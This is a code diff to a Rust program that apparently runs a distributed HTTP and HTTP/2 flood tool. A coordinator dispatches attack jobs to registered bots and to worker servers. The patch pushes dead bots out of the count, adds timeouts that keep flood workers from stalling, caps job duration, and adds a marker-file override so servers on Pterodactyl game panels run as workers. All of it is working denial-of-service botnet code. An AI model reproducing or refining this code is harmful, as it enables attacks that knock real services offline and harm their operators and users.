@@ -1,4 +1,4 @@
-use std::net::SocketAddr;
+﻿use std::net::SocketAddr;
 use std::collections::VecDeque;
 use std::sync::atomic::{AtomicUsize, Ordering};
 #[cfg(target_has_atomic = "64")]
@@ -165,12 +165,24 @@ fn bots() -> &'static std::sync::Mutex<std::collections::HashMap<String, BotEntr
     BOTS.get_or_init(|| std::sync::Mutex::new(std::collections::HashMap::new()))
 }
 
+/// Drop bot entries whose connection died without the handler noticing
+/// (killed process / half-open socket). Without this, dead bots keep
+/// accumulating queued job lines and inflate the reported bot count.
+fn sweep_dead_bots() {
+    if let Ok(mut map) = bots().lock() {
+        let now = Instant::now();
+        map.retain(|_, b| now.duration_since(b.last_seen) < Duration::from_secs(90));
+    }
+}
+
 fn bots_count() -> usize {
+    sweep_dead_bots();
     bots().lock().map(|m| m.len()).unwrap_or(0)
 }
 
 /// Push one job line (or STOP line) to every registered bot.
 fn bots_enqueue(line: &str) {
+    sweep_dead_bots();
     if let Ok(mut map) = bots().lock() {
         for b in map.values_mut() {
             b.queue.push_back(line.to_string());
@@ -612,7 +624,7 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
         let body = format!(
             r#"{{"status":"ok","active_jobs":{},"role":"{}","requests":{},"bytes":{},"errors":{},"bots":{}}}"#,
             ACTIVE_JOBS.load(Ordering::Relaxed),
-            if listen_port() == COORDINATOR_PORT { "coordinator" } else { "worker" },
+            if is_coordinator() { "coordinator" } else { "worker" },
             ATTACK_REQS.load(Ordering::Relaxed),
             ATTACK_BYTES.load(Ordering::Relaxed),
             ATTACK_ERRORS.load(Ordering::Relaxed),
@@ -634,6 +646,7 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
             send_json(&mut sock, 403, r#"{"status":"error","message":"invalid token"}"#).await?;
             return Ok(());
         }
+        sweep_dead_bots();
         let mut out = String::from("[");
         if let Ok(map) = bots().lock() {
             let mut first = true;
@@ -702,7 +715,7 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
         let sid = path.trim_start_matches("/api/stop/").to_string();
         let mut stopped_any = false;
         let mut workers_out = String::from("[]");
-        if listen_port() == COORDINATOR_PORT {
+        if is_coordinator() {
             let children = coord_jobs()
                 .lock()
                 .ok()
@@ -993,13 +1006,14 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
         if ignore4xx { "true" } else { "false" }
     );
 
-    if listen_port() == COORDINATOR_PORT {
+    if is_coordinator() {
         let f = forward_attack(&fwd_query).await;
         let mut items = f.items.clone();
         let mut ok_count = f.ok;
         let mut children = f.children.clone();
 
         // Also dispatch to TCP raw bots (outbound connections on this port).
+        sweep_dead_bots();
         let bot_ids: Vec<String> = bots()
             .lock()
             .map(|m| m.keys().cloned().collect())
@@ -1063,9 +1077,13 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
     let jid = new_job_id();
     let cfg2 = cfg.clone();
     let jid2 = jid.clone();
+    let time_limit =
+        Duration::from_secs(cfg.time.max(1)).saturating_add(Duration::from_secs(5));
     let handle = tokio::spawn(async move {
         let _guard = ActiveGuard;
-        run_attack(cfg2).await;
+        // Hard cap per job: even if a worker task is stuck on a silent peer,
+        // dropping run_attack aborts every connection task in its JoinSet.
+        let _ = tokio::time::timeout(time_limit, run_attack(cfg2)).await;
         if let Ok(mut map) = local_jobs().lock() {
             map.remove(&jid2);
         }
@@ -1116,6 +1134,21 @@ fn is_arch_name(name: &str) -> bool {
             | "dlr.x86_64"
             | "dlr.aarch64"
     )
+}
+
+/// Role override: a panel-managed server may bind the coordinator port (3202)
+/// yet must run as a worker. Pterodactyl does not let us edit the startup
+/// command/env, so a local marker file `workermode` (cwd or /) forces worker.
+fn worker_forced() -> bool {
+    std::env::var("LARP_ROLE")
+        .map(|v| v.trim().eq_ignore_ascii_case("worker"))
+        .unwrap_or(false)
+        || std::path::Path::new("workermode").exists()
+        || std::path::Path::new("/workermode").exists()
+}
+
+fn is_coordinator() -> bool {
+    !worker_forced() && listen_port() == COORDINATOR_PORT
 }
 
 fn listen_port() -> u16 {
@@ -1671,14 +1704,39 @@ async fn worker(cfg: Arc<AttackCfg>, seed: u64, conns: usize) {
         }
 
         let req = build_request(cur.as_ref(), &mut rng);
-        let s = stream.as_mut().unwrap();
-        if s.write_all(&req).await.is_err() {
+        let io_to = deadline
+            .saturating_duration_since(Instant::now())
+            .min(Duration::from_secs(5))
+            .max(Duration::from_millis(50));
+        let wr = {
+            let s = stream.as_mut().unwrap();
+            tokio::time::timeout(io_to, s.write_all(&req)).await
+        };
+        if !matches!(wr, Ok(Ok(()))) {
             ATTACK_ERRORS.fetch_add(1, Ordering::Relaxed);
             stream = None;
             continue;
         }
         ATTACK_REQS.fetch_add(1, Ordering::Relaxed);
-        match read_response(s.as_mut(), &mut read_buf, &mut hdr_buf).await {
+        let io_to = deadline
+            .saturating_duration_since(Instant::now())
+            .min(Duration::from_secs(5))
+            .max(Duration::from_millis(50));
+        let rr = {
+            let s = stream.as_mut().unwrap();
+            tokio::time::timeout(
+                io_to,
+                read_response(s.as_mut(), &mut read_buf, &mut hdr_buf),
+            )
+            .await
+            .unwrap_or_else(|_| {
+                Err(std::io::Error::new(
+                    std::io::ErrorKind::TimedOut,
+                    "response timeout",
+                ))
+            })
+        };
+        match rr {
             Ok((code, keep)) => {
                 if !keep || cur.uniqueip || !cur.keepalive {
                     stream = None;
@@ -1733,9 +1791,14 @@ async fn h2_worker(cfg: Arc<AttackCfg>, seed: u64, conns: usize) {
                 continue;
             }
         };
-        let (mut send_req, conn) = match h2::client::handshake::<Stream>(stream).await {
-            Ok(x) => x,
-            Err(_) => {
+        let (mut send_req, conn) = match tokio::time::timeout(
+            Duration::from_secs(5),
+            h2::client::handshake::<Stream>(stream),
+        )
+        .await
+        {
+            Ok(Ok(x)) => x,
+            _ => {
                 ATTACK_ERRORS.fetch_add(1, Ordering::Relaxed);
                 sleep(Duration::from_millis(100)).await;
                 continue;
@@ -1754,13 +1817,21 @@ async fn h2_worker(cfg: Arc<AttackCfg>, seed: u64, conns: usize) {
                 Some(r) => r,
                 None => break,
             };
-            send_req = match send_req.ready().await {
-                Ok(s) => s,
-                Err(_) => break,
+            send_req = match tokio::time::timeout(Duration::from_secs(5), send_req.ready()).await {
+                Ok(Ok(s)) => s,
+                _ => break,
             };
             ATTACK_REQS.fetch_add(1, Ordering::Relaxed);
             let resp = match send_req.send_request(req, true) {
-                Ok((resp_fut, _body_tx)) => resp_fut.await,
+                Ok((resp_fut, _body_tx)) => {
+                    match tokio::time::timeout(Duration::from_secs(10), resp_fut).await {
+                        Ok(r) => r,
+                        Err(_) => {
+                            ATTACK_ERRORS.fetch_add(1, Ordering::Relaxed);
+                            break;
+                        }
+                    }
+                }
                 Err(_) => {
                     ATTACK_ERRORS.fetch_add(1, Ordering::Relaxed);
                     break;
@@ -1779,16 +1850,16 @@ async fn h2_worker(cfg: Arc<AttackCfg>, seed: u64, conns: usize) {
                     };
                     let mut body = resp.into_body();
                     loop {
-                        match body.data().await {
-                            Some(Ok(chunk)) => {
+                        match tokio::time::timeout(Duration::from_secs(10), body.data()).await {
+                            Ok(Some(Ok(chunk))) => {
                                 ATTACK_BYTES.fetch_add(chunk.len() as u64, Ordering::Relaxed);
                                 let _ = body.flow_control().release_capacity(chunk.len());
                             }
-                            Some(Err(_)) => {
+                            Ok(Some(Err(_))) | Err(_) => {
                                 ATTACK_ERRORS.fetch_add(1, Ordering::Relaxed);
                                 break;
                             }
-                            None => break,
+                            Ok(None) => break,
                         }
                     }
                     if let Some(loc) = location {
